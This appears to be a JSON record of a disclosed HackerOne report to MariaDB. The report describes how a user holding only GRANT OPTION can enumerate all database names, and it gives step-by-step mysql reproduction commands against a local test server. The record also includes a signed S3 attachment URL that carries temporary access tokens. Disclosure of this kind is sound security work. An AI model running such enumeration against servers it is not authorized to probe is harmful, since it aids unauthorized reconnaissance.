@@ -1,0 +1,127 @@
+{
+  "id": 3908287,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC8zOTA4Mjg3",
+  "url": "https://hackerone.com/reports/3908287",
+  "title": "GRANT OPTION-only user can enumerate all database names via SHOW DATABASES / I_S.SCHEMATA - incomplete fix of MDEV-37951",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "low",
+  "readable_substate": "Resolved",
+  "created_at": "2026-08-01T16:19:16.555Z",
+  "submitted_at": "2026-08-01T16:19:16.791Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "fr3akhacks",
+    "url": "/fr3akhacks",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/WwoCeytBxaCbD9zDk1nx2sEk/0310d38ec7d2e5369a68b98d485ef968a8332e5fbe896c6e25a8bb74657aa775"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 8724,
+    "url": "https://hackerone.com/mariadb",
+    "handle": "mariadb",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/008/724/6a67872926e894490b4fdc36cd6a3f59e300616b_original.png/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/008/724/6a67872926e894490b4fdc36cd6a3f59e300616b_original.png/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "MariaDB",
+      "twitter_handle": "mariadb_org",
+      "website": "https://mariadb.org",
+      "about": "MariaDB is a high performance, open source database that helps the world's busiest websites deliver more content, faster."
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": true,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": false,
+  "disclosed_at": "2026-12-04T12:16:55.460Z",
+  "bug_reporter_agreed_on_going_public_at": null,
+  "team_member_agreed_on_going_public_at": "2026-11-04T12:16:47.092Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\n\nA user with only the `GRANT OPTION` privilege can enumerate all database names on the server via `SHOW DATABASES` and `information_schema.SCHEMATA`, including databases to which they have zero access. This vulnerability persists on the latest MariaDB versions (12.3.2, 11.8.8, 11.4.12, 10.11.18, 11.5.2) verified on 2026-08-01, and remains present even on the 11.4 branch HEAD with the MDEV-37951 fix applied.\n\n## Technical Details\n\nMariaDB's fix for MDEV-37951 excluded `GRANT_ACL` at the `SHOW TABLES` sites but missed `fill_schema_schemata` (sql_show.cc:5714/5806/5837), which still tests raw `DB_ACLS | SHOW_DB_ACL`. Since `GRANT_ACL` is a bit inside `DB_ACLS` (privilege.h), users with only `GRANT OPTION` can list all schemas.\n\n## Affected Versions\n\n- 12.3.2 (latest LTS)\n- 11.8.8\n- 11.4.12\n- 10.11.18\n- 11.5.2\n- 11.4 branch HEAD (even with MDEV-37951 fix)\n\n## Steps to Reproduce\n\n### 1. Setup (as root)\n```bash\nmysql -h 127.0.0.1 -P 13306 -uroot -proot -e \"CREATE USER 'g'@'%' IDENTIFIED BY 'g'; GRANT GRANT OPTION ON *.* TO 'g'@'%'; CREATE TABLE acme.leak_test (id int, secret_data varchar(255));\"\n```\n\n### 2. Verify victim version\n```bash\nmysql -h 127.0.0.1 -P 13306 -uroot -proot -e \"SELECT VERSION(); SHOW VARIABLES LIKE 'version_comment';\"\n```\nOutput: `12.3.2-MariaDB-ubu2404 | mariadb.org binary distribution`\n\n### 3. Check attacker privileges\n```bash\nmysql -h 127.0.0.1 -P 13306 -ug -pg -e \"SHOW GRANTS FOR CURRENT_USER;\"\n```\nOutput: `GRANT USAGE ON *.* TO 'g'@'%' ... WITH GRANT OPTION`\n\n### 4. Confirm no real data access\n```bash\nmysql -h 127.0.0.1 -P 13306 -ug -pg -e \"SELECT * FROM acme.leak_test;\"\n```\nOutput: `ERROR 1142: SELECT command denied`\n\n### 5. Demonstrate the vulnerability\n```bash\n# Via SHOW DATABASES\nmysql -h 127.0.0.1 -P 13306 -ug -pg -e \"SHOW DATABASES;\"\n```\nOutput: `acme, information_schema, mysql, performance_schema, sys`\n\n```bash\n# Via information_schema\nmysql -h 127.0.0.1 -P 13306 -ug -pg -e \"SELECT schema_name FROM information_schema.schemata;\"\n```\nOutput: Same 5 schemas\n\n### 6. Marker proof\n```bash\nmysql -h 127.0.0.1 -P 13306 -ug -pg -e \"SHOW DATABASES;\" | grep pwn_proof_92528\n```\n\n### 7. Control test (zero-privilege user)\n```bash\nmysql -h 127.0.0.1 -P 13306 -un -pn -e \"SHOW DATABASES;\"\n```\nOutput: `information_schema` ONLY (correct behavior)\n\n### 8. MySQL baseline comparison\n```bash\nmysql -h 127.0.0.1 -P 13309 -ug -pg -e \"SHOW DATABASES; SHOW TABLES FROM mysql;\"\n```\nOutput: `information_schema, performance_schema | ERROR 1044` (MySQL correctly denies)\n\n### 9. Process list verification\nTerminal A:\n```bash\nmysql -h 127.0.0.1 -P 13306 -ug -pg -e \"SELECT SLEEP(20)\"\n```\n\nTerminal B:\n```bash\ndocker exec mdb123 mariadb -uroot -proot -e \"SELECT id,user,host,command,time FROM information_schema.processlist WHERE user='g';\"\n```\n\n### 10. Fixed-branch verification\n```bash\ndocker exec mdb-build /usr/local/mysql/bin/mariadb --socket=/tmp/mdb.sock -ug -pg -e \"SHOW DATABASES;\"\n```\nThe leak persists even with MDEV-37951 fix active (`SHOW TABLES` is now denied, but `SHOW DATABASES` still leaks).\n\n## Impact\n\n## Security Impact\n\nThis vulnerability allows complete database inventory disclosure to accounts with only `GRANT OPTION` privilege. An attacker with such an account (e.g., a junior administrator or provisioning account) can:\n\n1. **Enumerate all database names** on the server, including those they have no access to\n2. **Detect tenant presence** in multi-tenant environments\n3. **Gather reconnaissance information** for further attacks\n4. **Violate MariaDB's own security policy** as established in MDEV-37951\n\n## Severity Rationale\n\n- **Information disclosure** of database names only\n- **No data read/write** capabilities gained\n- **No authentication bypass**\n- Requires a valid `GRANT OPTION`-only account (typically provisioning or junior admin accounts)\n- MariaDB itself labeled the same vulnerability class as security-relevant in MDEV-37951\n- This report proves the fix is incomplete, as the sibling statement (`SHOW DATABASES` / `I_S.SCHEMATA`) remains exposed\n\n## Deviation from MySQL\n\nMySQL correctly denies this operation for `GRANT OPTION`-only users, returning only `information_schema` and `performance_schema`. MariaDB's divergent behavior creates a security gap for organizations migrating from or running alongside MySQL deployments.",
+  "weakness": {
+    "id": 18,
+    "name": "Information Disclosure"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [
+    {
+      "id": 6373041,
+      "file_name": "Screen_Recording_2026-08-01_at_8.42.38_PM.mov",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/0utlyb1m9tyja6z0y4aw8bz9l5xp?response-content-disposition=attachment%3B%20filename%3D%22Screen_Recording_2026-08-01_at_8.42.38_PM.mov%22%3B%20filename%2A%3DUTF-8%27%27Screen_Recording_2026-08-01_at_8.42.38_PM.mov&response-content-type=video%2Fquicktime&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQ7GI7SC54%2F20261204%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261204T173908Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjELf%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLXdlc3QtMiJIMEYCIQDMLhXE85tNuwi%2FstyGDow5g0veAuowuWFtWzp6Kn%2Fg8AIhALEcJic%2F717PPgIDfdhKL5S6x0jBhAW3MaMbuhWQJa5uKroFCID%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEQAxoMMDEzNjE5Mjc0ODQ5IgxC1QXJJ0sSEA2H3TAqjgXp%2FBqnoGBTA0XXhuouxM7Ecianwetz9tNTIZ9NgBtuCWHUYqMvhzIXzgV%2FzITsD4ghVA2At3vEqtepU4gmkZeduBNa1DDsUo0iZrXC9AS52hW0BeEzs7NUApFlTbUGxP4I%2FpR3N4%2FNYOXT63TO9DYcSa%2FFiVhNd9Otj82mn6zWiChBCxtQlmkC9cBVZN2rua8MC6o9QN2nR0xOC8seImK9XfaOd0rSGHhyZNVGtOi0gtnrynuVRKOXbkvim%2BUsH87SAeWlGtwX155qjBfYvsqngrqXykK4Itqugz51L8we%2FmHGVbWtoxAMhnJy9I5qG8tvcmq%2FKLkd7QKxIyjIcbbyBgLU0RmDZwZqTWHhIhqXKZG31VOUmcqjfXKlBiSg8yp4hftukeZ%2BkTfae0VzOSvXFJcOQWmSFbToENmV%2B0FQDAWIqFBGjVw5z%2FYhYy0hxn%2Fxnfj0OS9gUWmpskMWVEyz2mxuy1E4B9n%2BakBMIxh3tGPpycBUqz%2B%2BIACCdGHMKRGrtm7sb1WEWF1PM8sOWvWLPPuPo0WPpe42Ll6VXITjh7mVHxCLfYJ0uzg%2BvgiSDRq7TZhpwRQtRjzIM1tH2aiFf%2BHW%2Bd68Ha3VqP0vtxwBr9or1Zgy7rlrdwqu1XVGgnEIXxPdquH8tOBZJELMpKwl1CtiE6y1CvTKASvBeLgXwRCFSAwVcEjKCRmj7ebEoVWpt36A4wogcxCnVyxFoBOh6FBbWLb%2Bvpa4cLsu6Yvn76Ion%2B%2FEDJmxNIU2zAb0%2BfWznG5DjdINKpBVgeC%2FVkUTOhOchakSh1CPchT1vcIBre9R7Kr2NT4f7ctwwu9NhL9izJwZibV5yztqgkNLndocsFcH7lKuIAmDMi7zW1cwk6HL2AY6sAGv6qpyZpvcRv%2FDXOL3jZhPVM%2B9yJPRQ9bpdiCKmx1EpWIbzjKhNDP0YQt97iAjhBfImt7XtiuGEpjp%2FCnoManWZJXbR7cbvUYxCwKqpnaIO0zMNQXnuedA%2FQX1H3OaQ%2F1cHK5fdqaL1vHEeaRVsvlggTAP%2FxsZYiVS6CpXlKpPoUCzL27xXpS%2F66EY8VSGyEg7q0wqyPU9aQrwkO3Fa1IaBe88%2Bn1PPCz1uatMIsJdYw%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=16cf62be7f93c4df27fb56430d457ec4d47934f09a28324e78047642d18f8314",
+      "file_size": 35620530,
+      "type": "video/quicktime",
+      "moderated": null
+    }
+  ],
+  "allow_singular_disclosure_at": "2026-12-04T12:16:47.561Z",
+  "allow_singular_disclosure_after": -19341.017993063,
+  "singular_disclosure_allowed": true,
+  "vote_count": 3,
+  "voters": [
+    "otuken",
+    "0xmo3gza",
+    "2026"
+  ],
+  "severity": {
+    "rating": "low",
+    "author_type": "User"
+  },
+  "structured_scope": {
+    "databaseId": 10336,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "MariaDB Server & Connectors - Data corruption, exfiltration, disclosure",
+    "max_severity": "medium"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
